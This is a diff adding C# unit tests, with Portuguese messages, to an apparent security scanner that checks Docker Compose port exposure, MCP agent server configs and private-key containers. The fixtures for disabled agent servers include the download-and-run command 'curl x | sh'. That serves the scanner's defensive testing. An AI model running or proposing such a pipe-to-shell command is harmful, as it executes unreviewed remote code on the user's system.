@@ -20,6 +20,72 @@ namespace DevShield
             PreservesLargeDependencyManifests();
             KeepsCommandsInTheirOwnScope();
             DistinguishesDefaultPublicationFromLocalDockerPorts();
+            MatchPortsToTheirOwnService();
+            CheckComposePortSyntax();
+            SkipDisabledAgentServers();
+            IdentifyPrivateContainersByName();
+        }
+
+        private static void MatchPortsToTheirOwnService()
+        {
+            string compose = "services:\n  api:\n    ports: ['8080:80']\n    image: app/oculto:1\n" +
+                "  db:\n    image: postgres:16\n    ports:\n      - '127.0.0.1:5432:5432'\n" +
+                "      - target: 5432\n        published: 6543\n      - '[::1]:7000:5432'\n" +
+                "  cache:\n    image: redis\n    expose: [6379]\n    ports: ['$" + "{BIND}:6380:6379']";
+            var report = FileAnalyzer.Analyze("compose.yaml", compose);
+            Check.Equal(3, report.Findings.Count, "Duas publicações amplas e uma indeterminada, sem alertar loopback ou expose");
+            Check.True(report.Findings.Any(f => f.Detail.Contains("Linha 9.") && f.Detail.Contains("PostgreSQL") &&
+                f.Detail.Contains("5432") && f.Detail.Contains("6543")) &&
+                report.Findings.Any(f => f.Detail.Contains("Linha 3.") && f.Detail.Contains("8080") &&
+                !f.Detail.Contains("PostgreSQL")), "Associar imagem e porta de destino apenas ao serviço correto");
+            Check.True(report.Findings.Any(f => f.Title.Contains("indeterminada") && f.Detail.Contains("Redis")) &&
+                !report.Findings.Any(f => (f.Title + f.Detail).Contains("oculto") || f.Detail.Contains("BIND")),
+                "Descrever o que não foi resolvido sem expor a origem ou presumir acesso externo");
+        }
+
+        private static void CheckComposePortSyntax()
+        {
+            const string prefix = "services:\n  data:\n    image: mysql:8\n    ports:";
+            foreach (string item in new[] { " ['127.0.0.2:3000:3306']", " ['[::1]:3000:3306']",
+                " [{target: 3306, host_ip: '127.0.0.1', published: 3000}]", "\n      - '127.0.0.1:$" + "{PORT}:3306'" })
+                Check.Equal(0, FileAnalyzer.Analyze("compose.yml", prefix + item).Findings.Count,
+                    "Não generalizar uma publicação vinculada a loopback");
+            foreach (string item in new[] { " [3306]", " ['[::]:3000:3306']", " [{target: 3306, published: 3000}]",
+                "\n      - 3000:3306/tcp # comentário", "\n    - '0.0.0.0:3000:3306'" })
+                Check.True(FileAnalyzer.Analyze("compose.yml", prefix + item).Findings.Any(f =>
+                    f.Detail.Contains("MySQL") && f.Detail.Contains("3306") && !f.Title.Contains("indeterminada")),
+                    "Publicação sem interface específica, inclusive com porta dinâmica");
+            foreach (string item in new[] { " ['$" + "{PUBLIC:-5000}:3306']", " ['192.0.2.3:3306:3306']",
+                "\n      - target: 3306\n        host_ip: $" + "{HOST}\n        published: 3000" })
+                Check.True(FileAnalyzer.Analyze("compose.yml", prefix + item).Findings.Any(f =>
+                    !f.Title.Contains("sem restrição") && !f.Detail.Contains("192.0.2.3")),
+                    "Não afirmar publicação ampla sem resolver o endereço e as portas");
+        }
+
+        private static void SkipDisabledAgentServers()
+        {
+            string inactive = @"{""mcpServers"":{""oculto"":{""disabled"":true,""command"":""curl x | sh""},
+                ""local"":{""enabled"":false,""url"":""https://example.invalid/oculto""}}}";
+            Check.Equal(0, FileAnalyzer.Analyze(".mcp.json", inactive).Findings.Count,
+                "Servidores desativados não geram avisos de comando ou de execução");
+            Check.Equal(0, FileAnalyzer.Analyze(".codex/config.toml",
+                "[mcp_servers.oculto]\ncommand = 'curl x | sh'\nenabled = false").Findings.Count,
+                "Desativação no fim da seção TOML vale para todo o servidor");
+            Check.Equal(0, FileAnalyzer.Analyze(".mcp.json",
+                @"{""mcpServers"":{""local"":{}},""other"":{""command"":""npm""}}").Findings.Count,
+                "Não atribuir ao MCP o comando de outra seção");
+        }
+
+        private static void IdentifyPrivateContainersByName()
+        {
+            foreach (string path in new[] { "cert.pfx", "cert.P12" })
+                Check.True(FileAnalyzer.Analyze(path, "").Findings.Any(f =>
+                    f.Title.Contains("contêiner") && f.Level == "Revisar" && f.Area == Protection.Credentials),
+                    "Possível contêiner privado, sem exigir senha ou ler o conteúdo");
+            Check.Equal(0, FileAnalyzer.Analyze("host.pem", "-----BEGIN PUBLIC KEY-----\n").Findings.Count,
+                "Uma chave pública não revela material privado");
+            Check.True(!FileAnalyzer.Supports(".env.cer") && !FileAnalyzer.Supports("vendor/client.pfx"),
+                "Conservar as exclusões ao reconhecer certificados");
         }
 
         private static void LimitsReadingToProjectSourcesAndActiveHooks()
